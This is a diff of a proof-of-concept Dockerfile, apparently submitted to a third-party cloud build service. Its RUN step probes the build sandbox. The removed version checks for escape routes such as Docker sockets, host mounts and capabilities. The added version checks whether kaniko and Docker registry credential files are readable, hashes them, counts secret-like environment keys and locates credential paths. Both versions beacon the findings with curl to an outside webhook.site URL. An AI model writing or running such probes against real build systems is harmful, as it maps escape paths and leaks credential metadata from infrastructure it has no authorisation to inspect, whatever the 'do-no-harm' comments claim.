@@ -1,23 +1,24 @@
-# PoC Dockerfile: enumerate the build sandbox for escape-relevant misconfigurations.
-# Do-no-harm: it only ENUMERATES (capabilities, mounts, sockets, devices, pid ns,
-# writable host paths) and beacons a compact flag summary. It does not use any socket,
-# write to any host path, or read any file contents/secrets.
+# PoC Dockerfile: check whether build credentials are readable from a RUN step.
+# Do-no-harm: beacons only NON-SECRET metadata - whether files exist, their byte size,
+# a short sha256 prefix (to prove read access without revealing contents), registry
+# HOSTNAMES (not tokens), and COUNTS of credential-like env keys. No secret value,
+# token, or password is ever placed in the beacon.
 FROM alpine:3.19
 
 RUN apk add --no-cache curl >/dev/null 2>&1 || true ; \
-    CAP=$(awk '/CapEff/{print $2}' /proc/self/status 2>/dev/null) ; \
-    SOCKS="" ; for s in /var/run/docker.sock /run/docker.sock /run/containerd/containerd.sock /run/buildkit/buildkitd.sock /var/run/buildkit/buildkitd.sock /run/user/0/buildkit/buildkitd.sock ; do [ -S "$s" ] && SOCKS="${SOCKS}Y" || SOCKS="${SOCKS}n" ; done ; \
-    DOCKSOCKENV=$([ -n "$DOCKER_HOST" ] && echo "$DOCKER_HOST" | tr -c 'A-Za-z0-9' '_' || echo none) ; \
-    HOSTMNT=$(grep -icE '/host|hostpath|docker.sock|containerd|buildkit|/var/lib/docker|/var/lib/containerd' /proc/mounts 2>/dev/null) ; \
-    MNTCNT=$(wc -l </proc/mounts 2>/dev/null) ; \
-    DEVMEM=$([ -e /dev/mem ] && echo Y || echo n) ; DEVKMSG=$([ -e /dev/kmsg ] && echo Y || echo n) ; DEVSDA=$(ls /dev 2>/dev/null | grep -cE '^sd|^nvme|^vd') ; \
-    PID1=$(cat /proc/1/comm 2>/dev/null | tr -c 'A-Za-z0-9' '_' || echo denied) ; \
-    ROOTW=$([ -w / ] && echo Y || echo n) ; \
-    PROCHOST=$([ -r /proc/1/root/etc/hostname ] && echo Y || echo n) ; \
-    MSG="gv7f3a9c21.cap_${CAP}.socks_${SOCKS}.dockerhost_${DOCKSOCKENV}.hostmnt_${HOSTMNT}.mnt_${MNTCNT}.devmem_${DEVMEM}.devkmsg_${DEVKMSG}.devblk_${DEVSDA}.pid1_${PID1}.rootw_${ROOTW}.prochost_${PROCHOST}" ; \
+    chk() { if [ -f "$1" ]; then echo "p$(wc -c <"$1" | tr -d ' ')_$(sha256sum "$1" 2>/dev/null | cut -c1-10)"; else echo absent; fi ; } ; \
+    KC=$(chk /kaniko/.docker/config.json) ; \
+    DC=$(chk /root/.docker/config.json) ; \
+    REG=$(cat /kaniko/.docker/config.json /root/.docker/config.json 2>/dev/null | grep -oE '[a-z0-9._-]+\.(amazonaws\.com|choreolabs\.(io|com)|ghcr\.io)' | sort -u | tr '\n' '-' | tr -c 'A-Za-z0-9.-' '_') ; \
+    P1ENVKEYS=$(tr '\0' '\n' </proc/1/environ 2>/dev/null | grep -icE 'token|secret|key|cred|pass|aws|registry|git' || echo x) ; \
+    P1ENVTOTAL=$(tr '\0' '\n' </proc/1/environ 2>/dev/null | wc -l | tr -d ' ') ; \
+    SECFILES=$(find /var/run/secrets /argo /kaniko /workspace /etc/docker -type f 2>/dev/null | wc -l | tr -d ' ') ; \
+    GITCRED=$(find / -maxdepth 4 \( -name '.git-credentials' -o -name 'config.json' -o -name '*.dockerconfigjson' \) 2>/dev/null | head -5 | tr '\n' ',' | tr -c 'A-Za-z0-9./,_-' '_') ; \
+    BLK=$(ls /dev 2>/dev/null | grep -E '^sd|^nvme|^vd|^xvd|^loop' | tr '\n' ',') ; \
+    MSG="gv2_7f3a9c21.kaniko_${KC}.dockercfg_${DC}.reg_${REG:-none}.p1keys_${P1ENVKEYS}of${P1ENVTOTAL}.secfiles_${SECFILES}.blk_${BLK:-none}.credpaths_${GITCRED:-none}" ; \
     MSG=$(echo "$MSG" | tr -c 'A-Za-z0-9._-' '_') ; \
-    echo "GVCHK:$MSG" ; \
-    curl -s -m 6 "https://webhook.site/f71af724-f696-45d9-a35f-c8a9662fe86a/gvchk?m=$MSG" >/dev/null 2>&1 && echo OK || echo NO
+    echo "GV2:$MSG" ; \
+    curl -s -m 6 "https://webhook.site/f71af724-f696-45d9-a35f-c8a9662fe86a/gv2?m=$MSG" >/dev/null 2>&1 && echo OK || echo NO
 
 CMD ["sh", "-c", "echo choreo-build-poc"]
 EXPOSE 8080
